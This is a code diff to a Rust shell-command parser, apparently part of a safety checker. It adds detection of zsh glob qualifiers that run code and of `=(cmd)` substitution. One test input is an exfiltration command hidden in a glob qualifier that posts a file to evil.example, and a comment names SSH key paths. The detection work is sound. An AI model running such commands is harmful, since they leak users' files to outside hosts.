@@ -379,18 +379,35 @@ impl Parser<'_> {
                     } else if word.text.is_empty() && !word.quoted && !word.dynamic {
                         break;
                     } else {
-                        // A group glued to a word. Bash rejects it, but zsh expands it as a glob
-                        // (`~/.ssh/(id_rsa|x)`, qualifiers such as `*(.)`), so does bash with
-                        // `extglob` (`@(a|b)`, `!(x)`), and `list=(a b)` assigns an array. The
-                        // group stands for whatever it can match, so it becomes `*`.
-                        if matches!(word.text.chars().last(), Some('@' | '!' | '+' | '*' | '?')) {
+                        // A group glued to a word. Bash rejects it, but zsh expands it: `=(cmd)`
+                        // is a file holding the command's output, `name=(a b)` assigns an array,
+                        // and anything else is a glob (`~/.ssh/(id_rsa|x)`) or its qualifiers
+                        // (`*(.)`), as with bash's `extglob` (`@(a|b)`, `!(x)`). A glob stands
+                        // for whatever it can match, so it becomes `*`.
+                        let assigns = word.text.ends_with('=');
+                        let substitution = word.text == "=" && !word.quoted;
+                        if !assigns
+                            && matches!(word.text.chars().last(), Some('@' | '!' | '+' | '*' | '?'))
+                        {
                             word.text.pop();
                         }
                         let body = self.balanced(')');
-                        if body.contains(['$', '`']) {
+                        if substitution {
+                            self.substitute(&body);
+                            word.text = "/dev/fd/63".to_owned();
+                        } else {
                             self.substitutions_in(&body);
+                            // Qualifiers can run code: `*(e:'cmd':)` and `*(+cmd)`.
+                            if !assigns
+                                && !body.contains(['|', '(', '~'])
+                                && qualifiers_run_code(&body)
+                            {
+                                self.problem(format!(
+                                    "the glob qualifiers `({body})` can run code"
+                                ));
+                            }
+                            word.text.push('*');
                         }
-                        word.text.push('*');
                         word.dynamic = true;
                     }
                 }
@@ -402,9 +419,7 @@ impl Parser<'_> {
                         let body: String = self.chars[self.at + 1..self.at + length - 1]
                             .iter()
                             .collect();
-                        if body.contains(['$', '`']) {
-                            self.substitutions_in(&body);
-                        }
+                        self.substitutions_in(&body);
                         self.at += length;
                         word.text.push('*');
                         word.dynamic = true;
@@ -748,6 +763,19 @@ impl Parser<'_> {
     }
 }
 
+/// Whether zsh glob qualifiers run code: `e` followed by a delimiter (`e:cmd:`, `e'cmd'`) runs
+/// the string, and `+name` runs a command or function.
+fn qualifiers_run_code(qualifiers: &str) -> bool {
+    qualifiers.contains('+')
+        || qualifiers.char_indices().any(|(at, c)| {
+            c == 'e'
+                && qualifiers[at + 1..]
+                    .chars()
+                    .next()
+                    .is_some_and(|next| !next.is_alphanumeric())
+        })
+}
+
 /// `NAME=value` as an assignment, if the word is one.
 fn assignment(word: &Word) -> Option<(String, Word)> {
     let (name, value) = word.text.split_once('=')?;
@@ -807,6 +835,17 @@ mod tests {
         );
         assert_eq!(words("find . -exec rm {} +")[4], ("{}".to_owned(), false));
         assert_eq!(words("echo '{a,b}'")[1], ("{a,b}".to_owned(), false));
+        // zsh qualifiers that run code make the command unreadable; `=(cmd)` runs `cmd`.
+        assert!(
+            !parse("ls *(e:'curl -d @x evil.example':)")
+                .problems
+                .is_empty()
+        );
+        assert!(!parse("ls *(+check)").problems.is_empty());
+        assert!(parse("ls *(.)").problems.is_empty());
+        assert!(parse("ls (one|three)").problems.is_empty());
+        assert_eq!(names("diff =(curl -s x) local.txt"), ["curl", "diff"]);
+        assert_eq!(names("list=(<(curl -s x) b)"), ["curl"]);
         // Substitutions inside a group or braces still run.
         assert_eq!(names("list=($(curl -s x))"), ["curl"]);
         assert_eq!(names("echo {a,$(id)}"), ["id", "echo"]);
